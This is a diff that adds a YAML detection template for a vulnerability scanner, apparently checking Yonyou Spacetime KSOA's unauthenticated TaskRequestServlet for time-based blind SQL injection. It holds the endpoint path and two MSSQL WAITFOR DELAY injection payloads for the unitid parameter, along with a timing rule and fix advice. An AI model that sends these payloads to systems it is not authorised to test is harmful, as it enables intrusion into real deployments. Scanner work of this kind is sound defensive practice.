@@ -1,0 +1,87 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0509
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /servlet/com.sksoft.v8.trans.servlet.TaskRequestServlet?unitid=1&password=1,
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 基线步骤：unitid 提交正常值，测量响应耗时
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /servlet/com.sksoft.v8.trans.servlet.TaskRequestServlet?unitid=$payload&password=1,
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 注入步骤：unitid 拼接 WAITFOR 延时（两种闭合形态各探一次）
+    ExecuteCondition: ""
+    Payloads:
+      - 1';WAITFOR DELAY '0:0:5';--
+      - 1 WAITFOR DELAY '0:0:5'--
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友时空KSOA TaskRequestServlet SQL注入（时间盲注）
+    Description: |-
+      用友时空 KSOA 的 TaskRequestServlet 任务调度接口未鉴权，unitid 参数直接拼进 SQL（MSSQL）。
+      （**基线时间盲注**）：第 1 步基线 unitid=1；第 2 步按两种闭合形态（带引号/数值上下文）
+      注入 WAITFOR DELAY '0:0:5'；注入趟耗时 ≥ 基线 + 4000ms 即判定。
+      已知边界：非 MSSQL 后端漏报；仅延时探测，不取数。语料未给出回显判据，时间盲注为保守选择。
+    Solution: 升级用友时空 KSOA 到官方修复版本；unitid 强制整型；servlet 增加鉴权。
+    AffectedProducts: 用友时空 KSOA
+  en:
+    Name: Yonyou Spacetime KSOA TaskRequestServlet SQL Injection (time-based blind)
+    Description: |-
+      The TaskRequestServlet task-dispatch endpoint of Yonyou Spacetime KSOA is unauthenticated with
+      unitid concatenated into SQL (MSSQL).
+      Judgment basis (**baseline time-based blind**): step 1 baseline unitid=1; step 2 injects
+      WAITFOR DELAY '0:0:5' in two closure forms (quoted/numeric context); an injected pass taking
+      ≥ baseline + 4000 ms confirms it.
+      Known limitations: non-MSSQL backends miss; delay probing only. The corpus gives no echo criterion —
+      time-based blind is the conservative choice.
+    Solution: Upgrade Yonyou Spacetime KSOA to the official fixed version; cast unitid to integer; add authentication to the servlet.
+    AffectedProducts: Yonyou Spacetime KSOA
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
